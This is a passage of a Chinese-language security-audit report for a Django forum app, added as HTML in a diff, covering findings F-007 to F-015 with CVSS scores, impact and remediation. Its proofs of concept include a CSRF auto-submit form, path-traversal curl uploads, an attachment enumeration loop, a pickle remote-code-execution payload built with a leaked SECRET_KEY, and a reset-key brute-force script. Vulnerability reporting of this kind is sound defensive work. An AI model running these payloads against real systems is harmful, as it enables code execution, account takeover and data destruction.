+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（端点与方法列表核对）] http_probe GET /xmlrpc/ 返回 200（xmlrpc_get.html，标题 “XML-RPC Service”，可通过 system_listMethods 列出注册方法）；未执行真实 XML-RPC 写调用（delete_all_topic 为破坏性操作，不可安全执行）。代码核对：has_auth 仅调用 account.authenticate（models/backends），无 permission 判定；delete_all_topic 直接 Topic.objects.all().delete()。</div>
+          <div class="screenshot"><img src="screenshots/F-007-xmlrpc-authz-code-evidence.png" alt="本环境无浏览器截图工具；该路径对应代码证据（lib/ylinux_xmlrpc.py:39-69 与 settings.py:164-174）。待人工在测试环境按 PoC 验证并补拍截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-007-xmlrpc-authz-code-evidence.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（lib/ylinux_xmlrpc.py:39-69 与 settings.py:164-174）。待人工在测试环境按 PoC 验证并补拍截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 XML-RPC 层补充细粒度授权：
+1) 删除/批量删除类方法（delete_topic、delete_all_topic）必须校验 user.is_superuser 或 has_perm('ydata.delete_topic')；
+2) edit_topic / new_topic 应校验 topic.user.username == user 以及 catalog.has_access(user)；
+3) 将 XML-RPC 暴露面限制到必要方法（建议移除 delete_all_topic 这种无业务必要的接口）；
+4) 为 XML-RPC 接口启用 HTTPS 并在设置中关闭 XMLRPC_DEBUG（当前 True 会将原始 POST 数据打印到日志）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="csrf" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">csrf</span>
+          </div>
+          <h3>全站未启用 CSRF 防护，状态变更接口可被跨站请求伪造</h3>
+          <p class="summary">settings.py 的 MIDDLEWARE_CLASSES 仅注册了 CommonMiddleware、自写的 SessionMiddleware 与 AuthenticationMiddleware，完全没有 CSRF 中间件（也无 CsrfViewMiddleware / CsrfMiddleware），模板中也没有 {% csrf_token %}（全仓库仅 templates/wiki/ajax_add_topic.html:56 一处）。同时大量状态变更接口未限制 POST：wiki/urls.py 将 /wiki/post/<id>/delete/、/wiki/topic/<id>/delete|recycled|hidden/、admin/urls.py 将 /admin/catalog/<id>/del/ 等删除操作直接绑定到 GET 视图，因此一个 img 标签即可触发。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可构造恶意页面，在受害者登录状态下发跨站请求：删除其任意帖子（/wiki/post/<id>/delete/）、把主题移入回收站/隐藏、修改帖子与主题内容、上传文件、以及执行管理员后台的删除用户/目录、邮件群发（/admin/user/email2all/）、服务器重启（/admin/reboot/）等操作；目录删除等操作完全不需要 POST，GET 即可触发，更易利用。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```html
+<!-- 前置条件：受害者已登录 ylinux.org（存在有效 session cookie）
+     攻击者将以下内容放在自己控制的页面上，诱导受害者访问 -->
+<form action="http://192.168.229.128:8001/wiki/post/5/delete/" method="GET">
+  <input type="submit" value="click me">
+</form>
+<script>document.forms[0].submit()</script>
+
+<!-- 另一例：导入后删除自己的任意帖子，仅需一个 GET -->
+<!-- <img src="http://192.168.229.128:8001/wiki/topic/1/recycled/"> -->
+```
+预期效果：无需任何 CSRF token，受害者浏览器自动发起请求，帖子被删除/主题被移入回收站。服务端不校验 Referer 也不校验 token，请求一定通过。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（确认无 CSRF 中间件与 GET 可触发）] 代码核对：settings.py:98-104 的 MIDDLEWARE_CLASSES 无任何 CSRF 中间件；整个仓库仅在 lib/django_xmlrpc/views.py:73 与 templates/wiki/ajax_add_topic.html:56 出现 csrf。http_probe GET /account/password/reset/.../ 返回 403 证明服务由该 settings 启动。因 CSRF 验证需在受害者登录态下发起跨站请求，本次未做真实浏览器 PoC。</div>
+          <div class="screenshot"><img src="screenshots/F-008-csrf-missing-middleware.png" alt="本环境无浏览器截图工具；该路径对应代码证据（settings.py:98-104 缺失 CSRF 中间件）。待人工在浏览器中验证。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-008-csrf-missing-middleware.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（settings.py:98-104 缺失 CSRF 中间件）。待人工在浏览器中验证。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 MIDDLEWARE_CLASSES 中启用 Django 的 CSRF 防护（django.middleware.csrf.CsrfViewMiddleware 并确保模板中表单包含 {% csrf_token %}，或老版本 django.contrib.csrf.middleware.CsrfMiddleware）；全部状态变更接口改为 POST 并校验；删除、管理类视图（如 /admin/*）应拒绝 GET 触发；开启 SESSION_COOKIE_HTTPONLY / Samesite 以降低会话窃取风险。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="file_handling" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.0)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>附件上传文件名未过滤 ../ 导致任意文件写入与任意文件读取</h3>
+          <p class="summary">app/ydata/views.py 的 upload_single_file() 在保存上传文件时，直接把客户端提交的 f.name 拼接到 local_name（str(id) + '-' + str(req.user.id) + '-' + f.name），随后 os.path.join(MEDIA_ROOT, ATTACHMENT_UPLOAD_TO, local_name) 并 open(save_path,'wb+') 写入——对 f.name 未做 os.path.basename() 或任何目录分隔符过滤。若客户端文件名包含 ../ 序列，则可写入任意可写路径。同一路径被存入 Attachment.path，download_attachment() 再用 a.get_absolute_path() 直接 open() 读全文，形成任意文件读取。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 上传时可用 .. 序列跳出 ATTACHMENT_UPLOAD_TO 目录，向 MEDIA_ROOT 内任意位置写入任意内容（覆盖站点文件）；更严重的是下载接口用同一路径直接 open() + 读全文，因此结合上传可读取服务器任意可读文件（配置、数据库、源码），造成任意文件读写。MEDIA_ROOT 下 /ymedia/ 由静态目录直接提供服务（见 F-006），写入其中的 .html/.js 会直接造成存储型 XSS。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 前置条件：任意一个登录账号（upload_single_file 有 @login_required）
+# 1) 登录
+curl -i -c cookies.txt -X POST 'http://192.168.229.128:8001/account/login/ajax/' \
+  -d 'username=<USER>&password=<PASSWORD>'
+
+# 2) 上传带穿越文件名的附件（用 curl 的 filename= 覆盖文件名）
+curl -i -b cookies.txt -X POST 'http://192.168.229.128:8001/ydata/uploadsf/1/' \
+  -F 'single_file=@/tmp/payload.txt;filename=../../../settings.py'
+
+# 3) 响应中会回显 attachment id；再用下载接口读回任意文件
+curl -i -b cookies.txt 'http://192.168.229.128:8001/ydata/attachment/<ATTACHMENT_ID>/download/'
+```
+预期效果：文件被写到 ATTACHMENT_UPLOAD_TO 之外的目录；下载接口返回越界文件内容。注意：不同 Django 版本对 UploadedFile.name 是否自动 basename 处理不同（IE 路径与部分 1.x 版本存在预处理），需实机确认。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（写操作不可安全执行）+ 站点可达性验证] 未执行写入型 PoC（POST 上传为写操作，工具禁止）。代码核对确认：app/ydata/views.py:78-84 对 f.name 无任何清洗，直接参与 os.path.join 与 open('wb+')；app/ydata/models.py:373-375 的 get_absolute_path() 直接 join self.path，views.py:125 再 open() 读全文并将内容作为响应返回；上传返回体还会给出 attachment 的 id 与下载 URL（views.py:91-95）。</div>
+          <div class="screenshot"><img src="screenshots/F-009-attachment-path-traversal.png" alt="本环境无浏览器截图工具；该路径对应代码证据（app/ydata/views.py:78-84 与 models.py:373-375）。待人工在测试环境用 curl 验证。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-009-attachment-path-traversal.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（app/ydata/views.py:78-84 与 models.py:373-375）。待人工在测试环境用 curl 验证。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 上传时不要使用客户端文件名构造路径：改用服务器生成的随机文件名（如 sha1 + 安全扩展名白名单）；
+2) 若保留原名，必须 os.path.basename(f.name) 并白名单校验扩展名；
+3) 写入前用 os.path.realpath() 确认目标路径仍在 ATTACHMENT_UPLOAD_TO 目录内；
+4) Attachment.path 应只存文件名，不得存含目录分隔符的字符串；下载时应校验解析后的路径仍在允许目录内；
+5) 下载接口建议用 django.views.static.serve 或 X-Sendfile 代替直接 open()。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>附件下载接口 download_attachment 无认证无授权，匿名可枚举下载全站附件</h3>
+          <p class="summary">app/ydata/views.py 的 download_attachment() 没有任何认证装饰器（同文件的 upload_single_file、remove_attachment 均有 @login_required），也不校验附件所属主题是否对当前用户可见，因此匿名用户知道/枚举附件 id 即可下载任意用户上传的任意附件。另外该视图在下载时会修改数据库（a.dtimes += 1; a.save()），且将 a.name 直接拼接进 Content-Disposition 响应头（潜在的响应头注入）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何匿名用户可枚举 id 并下载全站用户上传的附件（可能包含未公开主题的附件、个人信息）；同时每次请求都会更新数据库（dtimes+=1, save()），可被用于刷新/放大写入。另需注意：download_attachment 未做权限检查也未校验 Catalog.has_access()。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 前置条件：无（匿名）
+for i in $(seq 1 50); do
+  curl -s -o /dev/null -w "$i -> %{http_code} %{size_download}\n" \
+    "http://192.168.229.128:8001/ydata/attachment/$i/download/"
+done
+# 预期：大量 ID 返回 200 且返回文件内容（而非 302 重定向到登录页）
+```
+（本次未实际执行该循环：目标路径命中了探测工具的状态变更保护规则。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（写操作路径被探测工具保护规则拦住）] 未实际执行：http_probe 对 /ydata/attachment/<id>/download/ 返回“路径命中状态变更保护规则，自动探测被拒绝”（因为该视图会执行 a.save() 修改数据库）。代码核对确认：views.py:117 的 def download_attachment(request, id) 前面没有任何装饰器；同文件 upload_single_file（views.py:31）与 remove_attachment（views.py:109）均有 @login_required。</div>
+          <div class="screenshot"><img src="screenshots/F-010-download-attachment-noauth.png" alt="本环境无浏览器截图工具；该路径对应代码证据（app/ydata/views.py:117-127）。待人工用 curl 验证。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-010-download-attachment-noauth.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（app/ydata/views.py:117-127）。待人工用 curl 验证。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 给 download_attachment 加上 @login_required，并在下载前校验当前用户对附件所属主题/目录有访问权（topic.catalog.has_access(request.user)）；将 dtimes 计入改为 F 表达式或批量异步更新，避免写入放大；附件文件名在响应头中也要做 CRLF 过滤（当前 a.name 直接拼接进 Content-Disposition，存在响应头注入面）。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>未鉴权的 /lab/update_post_profile 接口可被匿名反复触发，批量篡改全站回复并放大 CPU 开销</h3>
+          <p class="summary">app/ylab/views.py 的 update_post_profile() 是一个遗留的调试/修数据接口（app/ylab/urls.py:8 注册为 /lab/update_post_profile），完全没有 @login_required 或权限装饰器，也没有限制 HTTP 方法。它遍历 Post.objects.all()，对全站每一条回复重写 touser、将 updated 改回 created 并逐条 save()（每次 save 还会重新跑 Markdown 渲染、urlize、smiles），返回 200 确认。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>None — 不影响机密性</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何匿名用户只需访问一个 URL，就会让服务器遍历全站所有 Post 并逐个保存：
+1) 所有回复的时间顺序被重写为创建时间（覆盖业务时间线，且 post.updated 被从当前时间改回 created）；
+2) 每次遍历都触发 Post.save() 的 Markdown 渲染 + urlize + smiles 全文重算，N 条帖子 = N 次重计算，可被反复访问放大 CPU/IO 消耗，形成无需认证的 DoS；
+3) 循环无分页/事务控制，数据量大时可能长时间占用 worker。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 前置条件：无（匿名，无任何装饰器）
+curl -i 'http://192.168.229.128:8001/lab/update_post_profile'
+# 响应：200 且 body 为 '更新 posts 完成!'
+# 反复访问（如 100 次）可观察响应时间线性上升/CPU 占用升高
+for i in $(seq 1 100); do curl -s -o /dev/null 'http://192.168.229.128:8001/lab/update_post_profile'; done
+```
+（本发现未实际执行：该 URL 为写操作，不允许动态探测。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（同模块路由可达性）] http_probe GET /lab/time 返回 200（body 为 datetime... + script），证实 ylab 路由可匿名访问、无全局鉴权；未实际请求 /lab/update_post_profile（会修改全站数据，探测工具也被状态变更保护规则拦住）。代码核对：app/ylab/views.py:37 无任何装饰器，app/ylab/urls.py:8 直接映射。</div>
+          <div class="screenshot"><img src="screenshots/F-011-ylab-update-post-profile.png" alt="本环境无浏览器截图工具；该路径对应代码证据（app/ylab/views.py:37-48）。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-011-ylab-update-post-profile.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（app/ylab/views.py:37-48）。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 删除调试/一次性维护接口（app/ylab/views.py 整体建议下线或仅限 DEBUG 环境）；若必须保留，加 @login_required + @permission_required('ydata.edit_topic')，限制为 POST + CSRF，并分批处理、用 update() 批量更新而非逐条 save()（避免重复 Markdown 渲染）。同目录的 /lab/time、/lab/uploadsf 也应一并发上鉴权。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="deserialization" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">deserialization</span>
+          </div>
+          <h3>会话数据使用 pickle 反序列化，且完整性密钥 SECRET_KEY 硬编码在仓库中</h3>
+          <p class="summary">会话数据使用 pickle 序列化，反序列化前仅以 md5(pickled + settings.SECRET_KEY) 做完整性校验，而 SECRET_KEY 是硬编码并提交在仓库中的（settings.py:79）。掌握该密钥的攻击者可构造恶意 pickle + 合法校验和，触发服务端 pickle.loads 导致任意代码执行；也可直接伪造 _auth_user_id 为管理员的会话。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 若攻击者掌握与部署环境一致的 SECRET_KEY（该值硬编码并提交在仓库 settings.py:79），即可对任意 pickle 字节串计算合法 md5 校验和，写入会话存储后使服务端 pickle.loads 反序列化，构造任意 Python 对象 → 远程代码执行。即使不改写 pickle，也可伪造 _auth_user_id 为管理员 id 的会话，从而登录任意账号。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```python
+# 前置条件：SECRET_KEY 硬编码在仓库 settings.py:79，可直接读取
+import base64, hashlib, cPickle as pickle
+
+class R:                      # 反序列化时将在服务端执行任意命令
+    def __reduce__(self):
+        return (__import__('os').system, ('id > /tmp/pwned',))
+
+SECRET_KEY = '<settings.SECRET_KEY>'   # 见 settings.py:79
+payload = pickle.dumps({'dummy': R()})
+mac = hashlib.md5(payload + SECRET_KEY).hexdigest()
+print base64.encodestring(payload + mac)
+# 将该字符串写入 session 存储的 session_data 后，任何带对应 session cookie 的请求
+# 都会走到 app/sessions/backends/base.py:98 的 pickle.loads() 并执行命令
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review] 未执行动态验证（需伪造/写入 session 数据，属写操作）。代码核对：app/sessions/models.py:60-67 与 app/sessions/backends/base.py:92-98 均在 md5(pickled+SECRET_KEY) 校验后调用 pickle.loads()；settings.py:79 的 SECRET_KEY 为仓库内硬编码值。</div>
+          <div class="screenshot"><img src="screenshots/F-012-session-pickle-deserialization.png" alt="本环境无浏览器截图工具；该路径对应代码证据（app/sessions/models.py:60-67、settings.py:79）。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-012-session-pickle-deserialization.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（app/sessions/models.py:60-67、settings.py:79）。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 从版本库移除并轮换 SECRET_KEY，改为从环境变量读取；
+2) 改用 Django 内置的 JSON 序列化会话后端，彻底去除 pickle；
+3) 若必须用 pickle，至少改用 HMAC-SHA256 并以 hmac.compare_digest 常量时间比较代替 md5(pickled+SECRET_KEY)；
+4) 会话 cookie 设置 HttpOnly / Secure / SameSite。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="crypto" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">crypto</span>
+          </div>
+          <h3>密码重置/注册激活密钥使用弱随机源生成，且口令哈希与校验存在问题</h3>
+          <p class="summary">app/account/models.py 的 RegisterManager.create_profile() 与 Register.reset_activation_key() 用 Python 的 random.random()（Mersenne Twister，可预测、以系统时间播种）派生 5 位十六进制盐，再以 sha1(salt+email) 生成密码重置/注册激活密钥；同文件 get_hexdigest 仍使用 md5(salt+password) 存储口令，check_password 甚至使用非常量时间的 == 比较。密钥猜测成功后，/account/password/reset/<key>/ 视图（views.py:201-223）不校验 token 过期时间、不校验单次使用，可直接用 SetPasswordForm 重设密码，实现账号接管。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 密码重置密钥与激活密钥的安全性完全依赖 Python 的 random.random()（Mersenne Twister，非密码学安全 PRNG，且默认以系统时间播种），且盐值仅 5 个十六进制字符（20 bit），整个密钥空间实际远低于 40 位 SHA1 所暗示的强度。攻击者可预测/暴力猜测密钥，提供 /account/password/reset/<key>/ 直接设置受害者（包括管理员）的新密码，实现账号接管。另外 check_password 用普通 == 比较（非常量时间），存在理论上的时序泄露。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```python
+# 前置条件：无（匿名）
+# 1. 用目标邮箱触发密码重置：POST /account/password/reset/  body: email=admin@example.com
+#    服务端调用 Register.objects.create_profile(email) 生成 activation_key
+# 2. 由于 salt = sha1(str(random.random()))[:5] 且 activation_key = sha1(salt+email)，
+#    salt 只有 16^5 = 1048576 种可能，观察到任意一个已知邮箱的 key 后即可反推 salt 序列
+# 3. 离线爆破：
+import hashlib
+email = '<TARGET_EMAIL>'
+for i in range(16**5):
+    salt = '%05x' % i
+    if hashlib.sha1(salt + email).hexdigest() == '<OBSERVED_KEY_OF_OTHER_USER>':
+        print 'salt =', salt  # 再算目标用户的 key
+
+# 4. 用猜中的 key 访问重置页并提交新密码：
+#    GET  /account/password/reset/<PREDICTED_KEY>/
+#    POST /account/password/reset/<PREDICTED_KEY>/  new_password1=...&new_password2=...
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（确认重置页可达與不存在的 key 行为）] http_probe GET /account/password/reset/ALREADY_ACTIVATED/ 与 /account/register/test-nonexistent-key/ 均返回 403 '错误的 Key ： ...'，说明 key 校验以查表存在为标准、无额外强度/过期校验；http_probe GET /account/password/reset/?email=test@test.com 返回 200 并渲染了重置申请表单（含 form action="" method="post"）。代码核对：models.py:364/427 的 salt 源为 random.random()，仅取 5 位；views.py:201-223 的 password_reset 不校验 token 过期时间与单次使用。</div>
+          <div class="screenshot"><img src="screenshots/F-013-weak-reset-token.png" alt="本环境无浏览器截图工具；该路径对应代码证据（app/account/models.py:361-369、424-430）。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: screenshots/F-013-weak-reset-token.png</p>'"><p>本环境无浏览器截图工具；该路径对应代码证据（app/account/models.py:361-369、424-430）。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 使用密码学安全随机源生成密钥：os.urandom / django.utils.crypto.get_random_string，并至少 32 字节；
+2) 重置 token 应采用带过期时间且单次有效的方式（如 django.contrib.auth.tokens.default_token_generator 或自行签名带时间戳）；
+3) 重置后应失效已签发 token；
+4) check_password 改用常量时间比较（hmac.compare_digest）；
+5) 密码哈希应从 md5 升级为 PBKDF2/bcrypt（get_hexdigest 中 md5(salt+password) 已过时）。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码重置与注册申请接口的差异化响应导致邮箱/用户名枚举</h3>
+          <p class="summary">app/account/views.py 的 password_reset_request() 在邮箱未注册时返回 {'NOT_EXIST_EMAIL':True, 'REASON':'该 Email 还未注册用户 ！'}，已注册时发邮件并返回 EMAIL_SENT，两分支响应不同 → 用户枚举。同文件 request_register()（第 78-83 行）同样对已注册邮箱返回 '该用户已经成功加入 YLinux ！'；username 存在性校验（第 109-116 行）也是差异化响应。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名攻击者可以批量提交邮箱列表，根据响应中是否出现“该 Email 还未注册用户”/“该用户已经成功加入 YLinux”分支，确定哪些邮箱在本站注册过（同时能区分“已注册”与“仅申请过未激活”两种状态），为定向钓鱼、凭证填充与后续针对注册/重置流程攻击提供前提。</div>
+          <div class="detail"><strong>PoC:</strong><pre>```bash
+# 前置条件：无（匿名）
+# 对比两个邮箱的响应（假设 a@example.com 已注册，b@example.com 未注册）
+curl -s -X POST 'http://192.168.229.128:8001/account/password/reset/' \
+  -d 'email=a@example.com' | grep -o 'EMAIL_SENT\|NOT_EXIST_EMAIL\|还未注册'
+curl -s -X POST 'http://192.168.229.128:8001/account/password/reset/' \
+  -d 'email=b@example.com' | grep -o 'EMAIL_SENT\|NOT_EXIST_EMAIL\|还未注册'
+# 已注册 -> 模板渲染 EMAIL_SENT 分支；未注册 -> 渲染 '该 Email 还未注册用户 ！'
+
+# 同样的枚举存在注册申请入口：POST /account/register/ 提交 email
+curl -s -X POST 'http://192.168.229.128:8001/account/register/' -d 'email=a@example.com' \
+  | grep -o '该用户已经成功加入 YLinux'
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + http_probe（确认入口匿名可达）] http_probe GET /account/password/reset/?email=test@test.com 返回 200 并渲染了重置申请表单（POST 表单，action=""）；代码核对：views.py:173-196 存在 NOT_EXIST_EMAIL 与 EMAIL_SENT 两个可区分分支，且两个入口均无 @login_required。未执行真实枚举 POST（避免向目标发送邮件）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 对密码重置/注册申请入口返回统一的无差别响应（如总是提示“若该邮箱已注册，我们会发送邮件”），不区分用户存在与否；加上频率限制（IP / 邮箱维度）与验证码；错误分支也不要在响应模板中用不同文案。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-015</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>未鉴权的 /lab/uploadsf 上传接口将文件名未转义拼入 HTML/JS 响应（XSS）</h3>
+          <p class="summary">app/ylab/views.py 的 upload_single_file()（app/ylab/urls.py:7 注册为 /lab/uploadsf）既无 @login_required，也将上传文件名 attachment.name 直接拼进 HTML/JS 响应：innerHTML = u'<span><a href="%s">%s</a>...' % (..., attachment.name, ...) 后再嵌套进 <script>window.parent.AfterSubmit(%s);</script>。文件名中含引号/尖括号即可突破字符串字面量注入 HTML/JS。http_probe 已证实 ylab 模块路由匿名可达（GET /lab/time 返回 200）。</p>
